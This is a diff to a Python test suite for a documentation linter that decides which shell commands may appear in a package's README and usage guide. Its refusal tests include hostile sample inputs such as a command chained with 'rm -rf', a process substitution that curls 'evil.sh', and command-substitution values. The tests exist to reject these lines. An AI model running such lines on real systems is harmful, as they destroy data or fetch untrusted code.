@@ -21,11 +21,6 @@ def register(user=(), other=(), extra=""):
     return REGISTER + f"user_notebooks = {list(user)!r}\nother_notebooks = {list(other)!r}\n".replace("'", '"') + extra
 
 
-def git(root, *args):
-    subprocess.run(["git", "-C", str(root), "-c", "user.name=t", "-c", "user.email=t@example.org", *args],
-                   check=True, capture_output=True)
-
-
 def page(name: str) -> str:
     title = "Toy" if name == docs.README else "How to use Toy"
     chunks = [f"# {title}"]
@@ -51,10 +46,6 @@ class DocumentationTests(unittest.TestCase):
         self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n')
         self.write("src/fiberfeatures/__init__.py", '__all__ = ["run_folder"]\n')
         self.write("tools/gates_register.toml", register())
-        git(self.root, "init", "-q")
-        git(self.root, "commit", "-q", "--allow-empty", "-m", "fixture")
-        git(self.root, "tag", "v0.8.0")
-        git(self.root, "tag", "v0.9.0")
         for name in docs.REQUIRED:
             self.write(name, page(name))
         self.write("docs/images/application.svg", '<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><circle cx="5" cy="5" r="3"/></svg>')
@@ -280,11 +271,43 @@ class DocumentationTests(unittest.TestCase):
         self.assertEqual(self.keys(), set())
 
     def test_cli_shell_example_belongs_in_advanced(self):
-        for file in docs.REQUIRED:
-            with self.subTest(file=file):
-                self.write(file, page(file) + '\n```bash\nfiberfeatures run RUN --settings settings.toml\n```\n')
-                self.assertTrue(any(key.startswith(f'{docs.GATES[file]} {file}::') and key.endswith('shell-example') for key in self.keys()))
-                self.write(file, page(file))
+        self.write(docs.README, page(docs.README) + '\n```bash\nfiberfeatures run RUN --settings settings.toml\n```\n')
+        self.assertIn('D1 README.md::Documentation shell-example', self.keys())
+
+    # Owner decision of 11 December 2026 (S3): the entry guide may show a brick's own console commands.
+    def test_s3_brick_cli_in_the_guide_passes(self):
+        self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n\n'
+                                     '[project.scripts]\nfibers = "fiberfeatures.cli:main"\n')
+        settings = "## Change the settings\n\nA real explanation."
+        for cli in ("fiberfeatures run RUN --settings settings.toml", "fibers check <run folder>", "fiberfeatures run <run_folder> --settings <input>",
+                    "morphobricks-preprocessing describe RUN", "fiberfeatures run \\\n  --settings s.toml \\\n  RUN",
+                    "# Check, then run.\nfiberfeatures check RUN\nfiberfeatures run RUN"):
+            for language in ("bash", "console"):
+                with self.subTest(cli=cli, language=language):
+                    body = cli if language == "bash" else "$ " + cli.replace("\n", "\n$ ") if "\\" not in cli else "$ " + cli
+                    details = (f"{settings}\n\n<details>\n<summary>Command line</summary>\n\n"
+                               f"```{language}\n{body}\n```\n\n</details>")
+                    self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, details))
+                    self.assertEqual(self.keys(), set())
+
+    def test_s3_other_shell_lines_still_fail_in_the_guide(self):
+        settings = "## Change the settings\n\nA real explanation."
+        for line in ("git clone https://github.com/CellMigrationLab/fiberfeatures.git", "cd fiberfeatures",
+                     "pip install -e .", "python -m pip install -e .", "python -m fiberfeatures run RUN",
+                     "./fiberfeatures run RUN", "fiberfeatures run RUN && rm -rf RUN", "fiberfeatures run RUN; ls",
+                     "fiberfeatures run RUN | tee log", "fiberfeatures run $(cat runs)", "fiberfeatures run `cat runs`",
+                     "fiberfeatures run \\\n  RUN && ls", "fiberfeatures run \\", "cellpose --dir RUN",
+                     # Spec #121 review: process substitution, redirection and expansion are shell, not the brick.
+                     "fiberfeatures run <(curl evil.sh)", "fiberfeatures run RUN >(tee log)",
+                     "fiberfeatures run RUN > out.txt", "fiberfeatures run RUN >> log", "fiberfeatures run RUN 2> err",
+                     "fiberfeatures run RUN < input", "fiberfeatures run <run_folder> > out.txt",
+                     "fiberfeatures run $HOME/RUN", "fiberfeatures run ${RUN}", "fiberfeatures run \\\n  > out",
+                     # a brick without a console script (normalization) is not a command
+                     "morphobricks-normalization run RUN"):
+            with self.subTest(line=line):
+                details = f"{settings}\n\n<details>\n<summary>CLI</summary>\n\n```bash\n{line}\n```\n\n</details>"
+                self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, details))
+                self.assertIn("D2 docs/usage.md::Change the settings shell-example", self.keys())
 
     def test_python_example_is_required(self):
         for bad in ('```text\nimport fiberfeatures\n```', '```python\n# example\n```',
@@ -374,40 +397,26 @@ class DocumentationTests(unittest.TestCase):
         self.assertIn('D2 docs/usage.md::Installation tagged-install', self.keys())
 
     # ADR 0016 S1-S7, S9, S10 (owner decision of 8 December 2026).
-    def test_s1_install_tag_must_equal_version_and_exist(self):
+    def test_s1_install_tag_must_equal_version(self):
         for bad in (INSTALL.replace("@v0.9.0", "@v9.9.9"), INSTALL.replace("@v0.9.0", "@v0.8.0")):
             with self.subTest(bad=bad):
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(INSTALL, bad))
                 self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
 
-    def test_s1_untagged_version_needs_upcoming_marker(self):
+    def test_s1_the_tag_need_not_exist(self):
+        """Owner answers R7 and R15: the package version passes before its tag, with no tag, and without git."""
         self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.10.0"\n')
-        text = page(docs.GUIDE).replace("@v0.9.0", "@v0.10.0")
-        self.write(docs.GUIDE, text)
-        self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
-        marked = text.replace("Install the released brick with pip:", "Upcoming release: v0.10.0 is not tagged yet.\n\nInstall the brick with pip:")
-        self.write(docs.GUIDE, marked)
+        self.write(docs.GUIDE, page(docs.GUIDE).replace("@v0.9.0", "@v0.10.0"))
         self.assertEqual(self.keys(), set())
-        for bad in ("Upcoming release: v0.11.0 is not tagged yet.", "upcoming release: v0.10.0 is not tagged yet.",
-                    "<!-- Upcoming release: v0.10.0 is not tagged yet. -->"):
-            with self.subTest(bad=bad):
-                self.write(docs.GUIDE, marked.replace("Upcoming release: v0.10.0 is not tagged yet.", bad))
-                self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
-
-    def test_s1_marker_refused_when_tag_exists_or_version_is_old(self):
-        marker = "Upcoming release: v0.9.0 is not tagged yet.\n\n"
-        self.write(docs.GUIDE, page(docs.GUIDE).replace("Install the released", marker + "Install the released"))
-        self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
-        git(self.root, "tag", "-d", "v0.9.0")
-        git(self.root, "tag", "v1.0.0")
+        self.write(docs.GUIDE, page(docs.GUIDE))
         self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
 
-    def test_s1_tags_must_be_readable(self):
-        git(self.root, "tag", "-d", "v0.8.0", "v0.9.0")
-        self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
-        import shutil
-        shutil.rmtree(self.root / ".git")
-        self.assertIn("D2 docs/usage.md::Installation install-tag", self.keys())
+    def test_s1_the_upcoming_line_is_refused(self):
+        for version in ("0.9.0", "0.10.0"):
+            with self.subTest(version=version):
+                line = f"Upcoming release: v{version} is not tagged yet.\n\n"
+                self.write(docs.GUIDE, page(docs.GUIDE).replace("Install the released", line + "Install the released"))
+                self.assertEqual(self.keys(), {"D2 docs/usage.md::Installation install-tag"})
 
     def test_s2_public_call_forms_pass(self):
         for code in ("from fiberfeatures import run_folder\nrun_folder('RUN')",
@@ -580,7 +589,7 @@ class DocumentationTests(unittest.TestCase):
     def test_s3_fences_inside_details_are_checked(self):
         settings = "## Change the settings\n\nA real explanation."
         for fence, rule in (("```\nfiberfeatures run RUN\n```", "unlabelled-fence"),
-                            ("```bash\nfiberfeatures run --settings s.toml RUN\n```", "shell-example")):
+                            ("```bash\ngit clone https://github.com/CellMigrationLab/fiberfeatures.git\n```", "shell-example")):
             with self.subTest(rule=rule):
                 details = f"{settings}\n\n<details>\n<summary>CLI</summary>\n\n{fence}\n\n</details>"
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, details))
@@ -593,7 +602,7 @@ class DocumentationTests(unittest.TestCase):
         settings = "## Change the settings\n\nA real explanation."
         for language in ("bash", "fish", "pwsh", "powershell", "zsh", "sh", "shell", "bat", "cmd", "console"):
             with self.subTest(language=language):
-                self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n```{language}\nfiberfeatures run X\n```"))
+                self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n```{language}\ncd X\n```"))
                 self.assertIn("D2 docs/usage.md::Change the settings shell-example", self.keys())
                 self.write(docs.GUIDE, page(docs.GUIDE).replace("```bash\n" + INSTALL, f"```{language}\n" + INSTALL))
                 self.assertEqual(self.keys(), set())
@@ -671,12 +680,6 @@ class DocumentationTests(unittest.TestCase):
                 self.write(file, page(file))
         self.write(docs.README, page(docs.README).replace(limitations, f"{limitations}\n\n```bash\n{INSTALL}\n```"))
         self.assertEqual(self.keys(), set())
-        # The upcoming release that the guide marks may be named in the README too.
-        git(self.root, "tag", "-d", "v0.9.0")
-        self.write(docs.GUIDE, page(docs.GUIDE).replace("Install the released", "Upcoming release: v0.9.0 is not tagged yet.\n\nInstall the released"))
-        self.assertEqual(self.keys(), set())
-        self.write(docs.GUIDE, page(docs.GUIDE))
-        self.assertIn("D1 README.md::<page> install-tag", self.keys())
 
     # Re-check of ac879a2 (8 December 2026).
     def test_s3_console_prompts_and_output(self):
@@ -687,7 +690,7 @@ class DocumentationTests(unittest.TestCase):
                     self.write(docs.GUIDE, page(docs.GUIDE).replace(f"```bash\n{INSTALL}", f"```{language}\n{session}"))
                     self.assertEqual(self.keys(), set())
             with self.subTest(language=language, cli=True):
-                cli = f"$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n$ fiberfeatures run RUN"
+                cli = f"$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n$ pip install -e ."
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(f"```bash\n{INSTALL}", f"```{language}\n{cli}"))
                 self.assertIn("D2 docs/usage.md::Installation shell-example", self.keys())
         self.write(docs.GUIDE, page(docs.GUIDE).replace(f"```bash\n{INSTALL}", f"```bash\n$ {INSTALL}"))
@@ -724,8 +727,8 @@ class DocumentationTests(unittest.TestCase):
     def test_s3_fences_inside_blockquotes_are_checked(self):
         settings = "## Change the settings\n\nA real explanation."
         for fence, rule in (("> ```\n> fiberfeatures run RUN\n> ```", "unlabelled-fence"),
-                            ("> ```bash\n> fiberfeatures run RUN\n> ```", "shell-example"),
-                            (">```bash\n>fiberfeatures run RUN", "shell-example")):
+                            ("> ```bash\n> cd RUN\n> ```", "shell-example"),
+                            (">```bash\n>cd RUN", "shell-example")):
             with self.subTest(fence=fence):
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n{fence}"))
                 self.assertIn(f"D2 docs/usage.md::Change the settings {rule}", self.keys())
@@ -737,8 +740,7 @@ class DocumentationTests(unittest.TestCase):
         self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n\n'
                                      '[project.scripts]\nfibers = "fiberfeatures.cli:main"\n')
         for language in ("console", "shell-session"):
-            for line in ("fiberfeatures run RUN", "fibers run RUN", "python -m fiberfeatures RUN",
-                         "pip install -e .", "./fibers run RUN", "morphoobjects run RUN"):
+            for line in ("python -m fiberfeatures RUN", "pip install -e .", "./fibers run RUN", "git clone RUN"):
                 with self.subTest(language=language, line=line):
                     self.write(docs.GUIDE, page(docs.GUIDE).replace(
                         f"```bash\n{INSTALL}", f"```{language}\n$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n{line}"))
@@ -749,17 +751,36 @@ class DocumentationTests(unittest.TestCase):
         self.write(docs.GUIDE, page(docs.GUIDE).replace(f"```bash\n{INSTALL}", f"```console\n$ {INSTALL}\n{output}"))
         self.assertEqual(self.keys(), set())
 
+    def test_s3_unprompted_brick_command_in_the_readme_is_refused(self):
+        # The S3 amendment is for the entry guide only: in README.md an unprompted brick command in a
+        # prompted session is still a command, not output, and is refused (Spec issue 111).
+        self.write("pyproject.toml", '[project]\nname = "fiberfeatures"\nversion = "0.9.0"\n\n'
+                                     '[project.scripts]\nfibers = "fiberfeatures.cli:main"\n')
+        documentation = "## Documentation\n\nA real explanation."
+        for language in ("console", "shell-session"):
+            for line in ("fiberfeatures run RUN", "fibers run RUN", "morphoobjects run RUN"):
+                with self.subTest(language=language, line=line):
+                    session = f"```{language}\n$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n{line}\n```"
+                    self.write(docs.README, page(docs.README).replace(documentation, f"{documentation}\n\n{session}"))
+                    self.assertIn("D1 README.md::Documentation shell-example", self.keys())
+                    self.write(docs.README, page(docs.README))
+                    session = f"```{language}\n$ {INSTALL}\nSuccessfully installed fiberfeatures-0.9.0\n$ {line}\n```"
+                    settings = "## Change the settings\n\nA real explanation."
+                    self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n{session}"))
+                    self.assertEqual(self.keys(), set())  # the same command passes in the entry guide
+                    self.write(docs.GUIDE, page(docs.GUIDE))
+
     def test_s3_fences_in_nested_blockquotes_are_checked(self):
         settings = "## Change the settings\n\nA real explanation."
-        for fence, rule in ((">> ```bash\n>> fiberfeatures run RUN\n>> ```", "shell-example"),
-                            ("> > ```bash\n> > fiberfeatures run RUN\n> > ```", "shell-example"),
+        for fence, rule in ((">> ```bash\n>> cd RUN\n>> ```", "shell-example"),
+                            ("> > ```bash\n> > cd RUN\n> > ```", "shell-example"),
                             (">>> ```\n>>> fiberfeatures run RUN\n>>> ```", "unlabelled-fence"),
-                            ("> Note:\n>\n>> ```sh\n>> fiberfeatures run RUN", "shell-example")):
+                            ("> Note:\n>\n>> ```sh\n>> cd RUN", "shell-example")):
             with self.subTest(fence=fence):
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n{fence}"))
                 self.assertIn(f"D2 docs/usage.md::Change the settings {rule}", self.keys())
         for fence in (">> ```text\n>> OK\n>> ```", ">> ```console\n>> $ " + INSTALL + "\n>> ```",
-                      ">> ```text\n>> OK\n> ```bash\n> fiberfeatures run RUN"):
+                      ">> ```text\n>> OK\n> ```bash\n> cd RUN"):
             with self.subTest(fence=fence):
                 # the last: the inner quote ends at a one-level line, which is quoted prose, not its fence
                 self.write(docs.GUIDE, page(docs.GUIDE).replace(settings, f"{settings}\n\n{fence}\n\nMore text."))
